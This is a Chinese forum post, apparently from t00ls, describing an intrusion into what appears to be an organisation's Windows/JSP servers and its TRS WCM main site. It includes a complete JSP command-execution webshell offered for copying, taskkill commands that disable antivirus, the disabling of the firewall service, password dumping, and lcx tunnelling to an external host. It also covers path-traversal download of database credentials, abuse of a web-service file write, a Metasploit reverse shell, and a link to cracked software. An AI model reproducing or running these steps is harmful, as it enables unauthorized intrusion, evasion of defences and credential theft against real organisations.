+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/14073115097d23723cb9eda402.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/14073115097d23723cb9eda402.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;看到action=”hyindex.jsp”于是确定是jsp类型的网站了，至于HyResource document services到底是啥东西，连主页都带有hy字符，这些都不去管了，jsp对应的web服务器在<br>
+windows里没被降权的话，通常是以system权限运行的，只要我们能成功上传jsp马，就能拿到system权限了。<br>
+&nbsp; &nbsp;&nbsp; &nbsp; 在菜刀里面翻来翻去也没有找到jsp网站的根目录，只好上大马来搜了，探测出该服务器支持.net Framework 2.0.50727.3655，所以上asp.net大马，这里我上的是aspxspy，在<br>
+FileSearch里将“Search FileType”这一项改为jsp,“Path”这里就改为D:\，就是说搜索服务器内D:\下的所有jsp文件，如图37所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/140731151373d69b05f39eadef.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/140731151373d69b05f39eadef.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+过几分钟就会看到搜索结果，发现了D:\某目录下的所有jsp文件，如图38所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/14073115147b1e07ea83b25226.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/14073115147b1e07ea83b25226.jpg" class="size-full visible animated" width="448px"></a></div><br>
+<br>
+大概浏览了一下，发现服务器里有这么几个目录里存在jsp文件：<br>
+D:\chaoxing\110124dservices\Dservices\<br>
+<br>
+D:\chaoxing\hyservices02\HyServices<br>
+<br>
+D:\chaoxing\Reservices\ReServices<br>
+<br>
+D:\website\back\xxx\xxx\&nbsp; &nbsp;\\xxx为马赛克<br>
+<br>
+D:\website\LocalUser\yiyan\<br>
+<br>
+下面就是寻找网站缺省页hyindex.jsp页面的所在目录，直接在当前页面搜索hyindex.jsp关键字即可，如图40所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/140731151569fb46a70b58182b.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/140731151569fb46a70b58182b.jpg" class="size-full visible animated" width="421px"></a></div><br>
+<br>
+记录下绝对路径后打开菜刀切换到这个路径下：D:\chaoxing\hyservices02\HyServices\webapps\ROOT\，直接上我的jsp大马，但是悲催的是一上传就被杀，为啥前面的aspxspy你不杀？<br>
+我随便在cmd里面输入tasklist查看系统正在使用的安全软件进程，如图41所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311516e40001c400c68386.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311516e40001c400c68386.jpg" class="size-full visible animated" width="472px"></a></div><br>
+<br>
+原来服务器的安全软件是360主防+麦咖啡企业版，麦咖啡的杀毒引擎确实很好，手里的jsp大马都被杀完了，这里简单的对上面标注的进程做个说明：<br>
+McAfee进程：<br>
+frameworkservice.exe：升级服务<br>
+Mcshield.exe：核心进程<br>
+naPrdMgr：它是与frameworkservice.exe关联在一起的进程，如果关闭了frameworkservice.exe 它也会消失. <br>
+shstat.exe: 系统栏内的软件图标,关闭了它系统也处于保护状态<br>
+Vstskmgr.exe:这个进程属于系统服务.对应名为 network Associates Task Manager<br>
+<br>
+360进程：<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;ZhuDongFangYu.exe：360主动防御<br>
+<br>
+其中有一个大马虽然是上传成功了，但是大部分代码已经被kill掉，杀了个半残，当然是访问不到的了，看一下剩下的没有被杀的代码发现定义cmd命令执行的函数还未被杀掉，如图42所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/14073115173626076493207cd6.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/14073115173626076493207cd6.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+既然CMD函数部分未被杀，我立刻上传了cmd版的jsp webshell，成功上传，不知道的可以复制如下代码保存为*.jsp文件：<div id="code1"><pre><code class="java">&lt;%@ page language="java" import="java.util.*,java.io.*" pageEncoding="UTF-8"%&gt;&lt;%!public static String excuteCmd(String c) {StringBuilder line = new StringBuilder();try {Process pro = Runtime.getRuntime().exec(c);BufferedReader buf = new BufferedReader(new InputStreamReader(pro.getInputStream()));String temp = null;while ((temp = buf.readLine()) != null) {line.append(temp+"\n");}buf.close();} catch (Exception e) {line.append(e.getMessage());}return line.toString();}%&gt;&lt;%if("密码".equals(request.getParameter("pwd"))&amp;&amp;!"".equals(request.getParameter("cmd"))){out.println("&lt;pre&gt;"+excuteCmd(request.getParameter("cmd"))+"&lt;/pre&gt;");}else{out.println("密码或参数错误.");}%&gt;</code></pre></div>将代码里面的“密码”替换成你自己的密码，马的访问格式是:<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.xxx.com%2Fxiao.jsp%3Fpwd%3D" target="_blank">http://www.xxx.com/xiao.jsp?pwd=</a>密码&amp;cmd=CMD命令<br>
+我这里成功通过上传并完好，在浏览器里访问之，查看当前权限如图43所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311523ead00bf23d596250.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311523ead00bf23d596250.jpg" class="size-full visible animated" width="411px"></a></div><br>
+<br>
+这一步说明我们成功获取了系统的system权限，获取系统权限后的第一件事情结束掉系统里的防护软件与防火墙，前提要管理员不在线的前提下，不然很容易被发现，执行query+user命令查看<br>
+当前在线用户，如图44所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/14073115248f7a75ae0f1d53bf.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/14073115248f7a75ae0f1d53bf.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+发现administrator是断开状态，这下可以结束进程了，先是停止系统防火墙服务：net+stop+sharedaccess，注意了这个马在执行命令时不认空格，最好能在中间加上+号，如图45所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/140731152594d7f9988601bcf1.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/140731152594d7f9988601bcf1.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+接着就是结束360主防+麦咖啡的相关进程：<br>
+taskkill+/f+/t+/im+ZhuDongFangYu.exe<br>
+taskkill+/f+/t+/im+FrameworkService.exe<br>
+taskkill+/f+/t+/im+Mcshield.exe<br>
+taskkill+/f+/t+/im+vstskmgr.exe<br>
+taskkill+/f+/t+/shstat<br>
+<br>
+然后就是传大马上getpass到C:\RECYCLER\下抓密码，这里还需要上传大马是因为我之前用的cmd版的jsp webshell一直无法正常运行getpass程序，这里我直接抓Administrator的明文<br>
+密码好了，如图46所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311526d6a380257479fa2c.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311526d6a380257479fa2c.jpg" class="size-full visible animated" width="355px"></a></div><br>
+<br>
+在测试ping通外网测试的时候发现居然ping不通外网，再这样下去我还以为是DMZ区服务器呢，结果发现服务器在连接外网的两台服务器的80端口，估计是防火墙的策略防止了入站请求，<br>
+并未封出站的其他请求，如图47所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/14073115285536e4676199b6d2.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/14073115285536e4676199b6d2.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+这时大家都懂的，上传lcx到某台公网服务器上再在cmd下运行：<br>
+&gt;lcx -listen 1991 7001<br>
+再直接上传lcx.exe到目标服务器的C:\RECYCLER\下后，在webshell的终端执行:<br>
+&gt; lcx -slave 外网ip 1991 172.20.3.20 3389。<br>
+成功回显后在公网服务器上打开远程桌面连接127.0.0.1:7001，<br>
+登陆系统后，如图48所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311528b7b00ea3ad65985c.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311528b7b00ea3ad65985c.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+在服务器中打开IIS6.0查看网站，发现了更多的二级域名网站，看来这服务器接管了企业里的80%的二级域名访问业务，如图49所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311529dd70ddcdb8540ec8.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311529dd70ddcdb8540ec8.jpg" class="size-full visible animated" width="181px"></a></div><br>
+<br>
+在管理员的桌面上发现Mysql的密码记事本，打开本服务器的Mysql终端登陆，发现Mysql里只是几个默认的数据库而已，打开服务器里的SQL SERVER 2000发现了服务器里的部门主要业<br>
+务数据，利用价值大大滴呀，如图50所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/140731153262133fdf1f8660af.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/140731153262133fdf1f8660af.jpg" class="size-full visible animated" width="231px"></a></div><br>
+<br>
+这些似乎对我们找主站服务器都没啥帮助，不过我在翻看IE浏览器里的历史记录信息时偶然发现了主站服务器的被访问记录（当前登陆的administrator用户），如图51所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311536039160134d390bc2.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311536039160134d390bc2.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+也就是说管理员在本服务器上通过内网访问过主站，在172.20.3.12这个历史访问文件夹里还找到了主站服务器的另一个页面，如上图里面的“TRS WCM V6.0 首页”，<br>
+原来主站服务器80端口自然是IIS6.0下的WEB服务了，端口7001提供TRS WCM V6.0的WEB访问服务，也是一个jsp网站，知道这一点后，我在我的系统上打开主站<a href="https://www.t00ls.com/" target="_blank">www.xxx.cn:7001</a>，<br>
+于是立即跳转到了TRS WCM V6.0的登陆界面，后来发现在未登录的情况下TRS WCM V6.0禁止访问根目录下的任何jsp文件，如图52所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/14073115392f678da80378b10a.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/14073115392f678da80378b10a.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+据了解TRS WCM涵盖网站建立、内容服务、内容传递等内容价值链的各个方面，将结构化和非结构化信息提供给所有用户。<br>
+既然在外网能访问TRS WCM，那就方便许多了，由于是第一次遇到此系统，所以去wooyun上搜了一下相关漏洞利用方式，发现其实wooyun上公布的对这个系统的漏洞利用方式还是很多的，<br>
+都是些高危漏洞，其中有三个高危漏洞可以很好的利用一下，TRS WCM多为gov站点使用，不过这里遇到了就学习一下，相关连接如下：<br>
+（1）TRS WCM后台SQL注入一枚<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.wooyun.org%2Fbugs%2Fwooyun-2010-058052" target="_blank">http://www.wooyun.org/bugs/wooyun-2010-058052</a><br>
+<br>
+（2）TRS的WCM6漏洞权限绕过以及绕过密码的登陆方式<br>
+&nbsp; &nbsp;&nbsp;&nbsp;<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.wooyun.org%2Fbugs%2Fwooyun-2010-017198" target="_blank">http://www.wooyun.org/bugs/wooyun-2010-017198</a><br>
+<br>
+（3）TRS WCM 6.X系统任意文件写入漏洞<br>
+&nbsp; &nbsp;&nbsp;&nbsp;<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.wooyun.org%2Fbugs%2Fwooyun-2010-034315" target="_blank">http://www.wooyun.org/bugs/wooyun-2010-034315</a><br>
+<br>
+（4）TRS内容管理平台用户注册逻辑漏洞<br>
+&nbsp; &nbsp;&nbsp;&nbsp;<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.wooyun.org%2Fbugs%2Fwooyun-2012-08966" target="_blank">http://www.wooyun.org/bugs/wooyun-2012-08966</a><br>
+<br>
+针对现在的环境（1）种情况是无法利用的，（1）要有管理员登陆权限，在登陆入口处<a href="https://www.t00ls.com/" target="_blank">http://www.xxx.cn:7001/wcm/WCMV6/login.jsp</a>尝试了TRS默认密码、弱口令还有前面搜集到的<br>
+信息都登陆失败，这里可能会想到用（2）种方式来绕过密码的登陆方式，但是问题是网站里并没有wcm/infoview.do的映射，也就无法找到管理员的登陆信息，我想可能是版本不一样吧，即<br>
+使找到了也是MD5加密只取半截的情况。<br>
+接着我突然想到的一个思路是，我手上已经有内网里的主要业务服务器（172.20.3.20）了，不妨利用（4）种方式直接下载数据库配置文件来获取数据库的连接信息，说不定还可以将读取到<br>
+的密码运用到其他内网数据库服务器上，如果是sa用户那就这接拿下服务器了，这个思路的前提是在172.20.3.20服务器上可以连接主站172.20.3.12的MSSQL数据库，才可以直接拿下主站<br>
+服务器这里已经验证可以在当前拿下的内网机器里连接到172.20.3.12的1433端口，扫描过程就不细说了。<br>
+网址加上：wcm/console/auth/reg_newuser.jsp，也就是访问<a href="https://www.t00ls.com/" target="_blank">http://www.xxx.cn:7001/wcm/console/auth/reg_newuser.jsp</a><br>
+注册的时候，注意使用firebug修改“真实姓名”的表单，如图53所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/140731154482891607e8f0fe8c.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/140731154482891607e8f0fe8c.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+直接将“name”元素由“TRUENAME”修改为“STATUS”，即将“真实姓名”表单改成 STATUS 值为 30，或增加STATUS字段表单，修改完后去提交才发现无法点击“确定”提交表单信息，“确定”按钮<br>
+不是灰色按钮，但是就是点击后无反应的情况，难不成“确定”按钮被disable了？既然这样还可以修改HTML为enable来恢复正常，可是HTML没有相关的代码，如图54所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311545bdbd4cb98ced1d93.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311545bdbd4cb98ced1d93.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+在wooyun上也看到刺刺大牛遇到这种情况，他的情况也是Firefox访问wcm/console/auth/reg_newuser.jsp这个页面，点击不了提交的“确定”， 也有可能是有的WCM版本注册这里的程序被修<br>
+改过，提交会报500错误；也有可能是CNVD的验证测试不够深入，大牛还说可以直接这对wcm/console/auth/reg_newuser_dowith.jsp POST提交也是成功了的，这种方式当然是可以的了，<br>
+有兴趣的可以去试试。<br>
+测试了其他浏览器发现只有IE系列的浏览器是可以正常提交表单的，但是IE10及以上的版本提交会报脚本错误，这里不知道怎么回事，我用的是IE10.0的，不过在IE10以下的还是可以的，IE10.0提交<br>
+会报错，微软在IE6.0以上的版本都嵌入了开发者工具集（按F12弹出），功能类似于Firebug。<br>
+这里我还是使用IE10.0来提交，不过这里需要将开发者工具中的“浏览器模式”改为IE10以下的版本，我选择的是“IE7”模式，如图55所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311547670b053d6c96079b.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311547670b053d6c96079b.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+与Firebug里面的操作一样，将“name”元素由“TRUENAME”修改为“STATUS”后点击“确定”，如图56所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/140731154867c86ce514e7d236.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/140731154867c86ce514e7d236.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+“请等待开通！”，但实际上已经开通了，因为 STATUS 字段让我们改成正常了，直接登录如图57所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311549c7a51b59a3815b88.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311549c7a51b59a3815b88.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+进入了后台并没啥操作权限，自然就无法利用TRS的后台SQL注入，在默认的相对路径的情况下可以直接访问wcm/file/read_file.jsp下载数据库配置文件config.xml，访问方式：<br>
+<a href="https://www.t00ls.com/" target="_blank">http://www.xxx.com:7001/wcm/file/read_file.jsp?FileName=U020120628383491551127/../../../../../Tomcat/webapps/wcm/WEB-INF/classes/trsconfig/domain/config.xml&amp;sDownName=xx</a><br>
+如图58所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311550aba970f9adc9a17d.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311550aba970f9adc9a17d.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+下载下来后打开代码如图59所示：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311551b206865c8109fd35.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311551b206865c8109fd35.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+在代码中发现了sqlserver的连接信息：sqlserver://172.20.3.2:1433/TRSWCMV6<br>
+连接的账号与密码：<br>
+connectionUser="sa" connectionPassword="Encryptedd2NtQDIwMDg."<br>
+发现账号是sa用户，密码是经过变态加密的字符串，至于什么样的加密手上没有源码所以很难破解，既然破解不了数据库密码那么就想办法先拿下主站服务器然后开嗅探也行。<br>
+接着就尝试webservice来上传jsp拿shell，针对这种情况我还专门用了几天时间去恶补jsp web service以及SoapUI的用法，在wooyun里并没有详细说明其利用方法，对<br>
+TRS利用方法有疑问的朋友也可以看看我的思路。<br>
+首先打开<a href="https://www.t00ls.com/" target="_blank">http://www.xxx.cn:7001/wcm/services</a>，web service信息如图60所示：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311552d5a715798e5e25b5.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311552d5a715798e5e25b5.jpg" class="size-full visible animated" width="344px"></a></div><br>
+<br>
+发现存在trs:templateservicefacade服务，这应该属于第三方插件吧，哈哈，trs:templateservicefacade服务的writeFile和writeSpecFile两个操作都可以向服务器写入文件，<br>
+这样我就直接进入trs:templateservicefacade后面的wsdl，打开了wsdl后就可以看到该服务的wsdl代码, 每个 Web Service服务都有一个描述文件（WSDL），它描述一个<br>
+Web Service 的如下方面：<br>
+（1）服务的端口（接收 SOAP 消息的端口）&nbsp;&nbsp;<br>
+（2）服务提供的操作 <br>
+（3）操作的输入输出格式的定义（通过 XMLSchema 定义输入输出格式）<br>
+以上简单科普一下，毕竟我接触这东西不久，Web Service大牛就飘过吧，这里我们的目标很简单，就是要利用trs:templateservicefacade服务的文件上传操作，就要修改XML代码来<br>
+定义输入输出，我很快的将wsdl代码导出保存为trstemplateservicefacade.xml到本地，用到的工具是SoapUI Pro 4.6.4，这个工具就是调用、修改XML、实现Web Service的<br>
+功能/负载/符合性测试，WEB性能测试的利器呀，在官网上普通版的是开源的，专业版的是收费的，不过5.0.0以下的专业版都已经被成功破解了，想要的可以PM我。<br>
+打开软件后，创建新SOAP项目，在“Project Name”里填写项目名称，这里我随便写个，然后在“Initial WSDL”里加载我刚才在浏览器里导出的trstemplateservicefacade.xml，<br>
+点击“OK”提交，如图61，图62所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/140731155585b7d273c389481e.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/140731155585b7d273c389481e.jpg" class="size-full visible animated" width="475px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311555244f152eb8124e9f.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311555244f152eb8124e9f.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+提交后会看到SoapUI自动读取WSDL文件并列出了相关服务功能，如图63所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311559b9920c051cace6d4.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311559b9920c051cace6d4.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+writeFile：提交上传文件请求需要相对路径<br>
+writeSpecFile：提交上传文件请求需要绝对路径&nbsp; &nbsp;<br>
+这里我还不清楚绝对路径，就只好用writeFile了，展开writeFile进入Request1，如图64所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/140731160099bbb3f65c533e7d.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/140731160099bbb3f65c533e7d.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+在“_pFileContent”与“_sFilePath”里的 带*号的选项是必填的，也就是说至少必须指定文件内容和文件上传路径，这里注意的是上传的文件内容就是经过base64加密后的内容，<br>
+上传路径指定其服务器相对路径。<br>
+这里我直接对XML代码进行编辑指定文件内容和路径，内容随便先提交几个字符上去，路径为默认，如图65所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/140731160106149b621d82b639.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/140731160106149b621d82b639.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+编辑完后点击界面上的绿色箭头提交上去，会在右侧返回服务器里上传文件的绝对路径信息，如图66，图67所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/140731160395eee0ddd4d594a2.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/140731160395eee0ddd4d594a2.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311603dc4a2c1c832f415e.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311603dc4a2c1c832f415e.jpg" class="size-full visible animated" width="413px"></a></div><br>
+<br>
+在后来的传jsp马的过程中还遇到了不少的挫折，传上去马访问后都报500错误，不知道服务器上Tomcat的配置哪里有问题啥的，如图68所示：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/14073116040236611d2ec8320d.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/14073116040236611d2ec8320d.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+马访问到了都不能正常解析，最后用到了kail linux里的Metasploit JSP Shell，直接利用java/jsp_shell_reverse_tcp模块生产jsp shell，再在MSF中调用exploit/multi/handler<br>
+来监听本地某端口，上传生成的jsp shell，再访问，就反弹到一个公网地址上（Kail linux连上公网IP的VPN），具体的就不说了，网上一大堆，反弹成功后如图69所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311605b02e53ec4d67195b.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311605b02e53ec4d67195b.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+权限是administrator，已经可以直接抓Hash了，发现了Symantec+360主防，最后附上相关截图：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/14073116067ced9153d455025b.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/14073116067ced9153d455025b.jpg" class="size-full visible animated" width="197px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/14073116070f130a71f19090ae.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/14073116070f130a71f19090ae.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+好吧，渗透就到这里吧，由于各种原因没有再进行深入的内网渗透，过程说得比较细，所以还是花了不少时间，亮点不多，用到的技术不是很复杂，主要是过程的分析，最后对SoapUI操作webservice上传插件做了简单的操作分析，wooyun上鶆鶈大牛公布此漏洞时并未说明其利用方法，小菜不才，大牛们就当是篇科普文吧。<br>
+<br>
+<br>
+<br>
+<br>
+<br>
+-----------------------------思路说明-----------------------------<br>
+<br>
+（1）可能会有小伙伴问为什么不直接使用第（3）种方式来写入jsp shell拿下主站服务器？原因是当时是第一次遇到搞webservice，一直在研究SoapUI调试XML，所以没有去急着尝试，而我想到如果能直接拿下sa账号，不仅能拿下主站服务器，其他数据库服务器也许就能不攻而破了（没想到config.xml的sa密码经过TRS的特殊处理），毕竟多使用一种方法就多条思路撒。<br>
+<br>
+（2）关于SoapUI通过writeFile写入文件到目录中返回的绝对路径格式为：<br>
+D:\TRS\TRSWCMV6\WCMData\systemp\ST201407\ST20140730\ST20140730516126408684./../../../../../Tomcat/webapps/wcm/WCMV6/demo/x.jsp<br>
+服务器中实际绝对路径：<br>
+D:\TRS\TRSWCMV6\Tomcat\webapps\wcm\WCMV6\demo\x.jsp<br>
+如图所示：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311610025014fb48c135cb.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311610025014fb48c135cb.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/14073116101552200a1248242a.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/14073116101552200a1248242a.jpg" class="size-full visible animated" width="465px"></a></div><br>
+<br>
+<br>
+此文图多难免漏点，发现漏点处PM一下我。<br>
+<br>
+---------------------------------------------------------附件下载---------------------------------------------------------<br>
+<br>
+SoapUI-Pro-x32-4.6.4 链接：<a href="https://pan.baidu.com/s/1kTwrMzt" target="_blank">http://pan.baidu.com/s/1kTwrMzt</a> 密码：qnai<br>
+<br>
+SoapUI-Pro 4.6.4破解&nbsp;&nbsp;链接：<a href="https://pan.baidu.com/s/11ZLzo" target="_blank">http://pan.baidu.com/s/11ZLzo</a> 密码：ss2a<br>
+<br>
+<br>
+End<br>
+----------------------------------参考-----------------------------------------------------------------------<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.wooyun.org%2Fbugs%2Fwooyun-2010-058052" target="_blank">http://www.wooyun.org/bugs/wooyun-2010-058052</a><br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.wooyun.org%2Fbugs%2Fwooyun-2010-017198" target="_blank">http://www.wooyun.org/bugs/wooyun-2010-017198</a><br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.wooyun.org%2Fbugs%2Fwooyun-2010-034315" target="_blank">http://www.wooyun.org/bugs/wooyun-2010-034315</a><br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.wooyun.org%2Fbugs%2Fwooyun-2012-08966" target="_blank">http://www.wooyun.org/bugs/wooyun-2012-08966</a></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/62/71_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6271.html"><span>0xTback</span></a><span class="posts">15篇文章</span><span class="posts">555篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
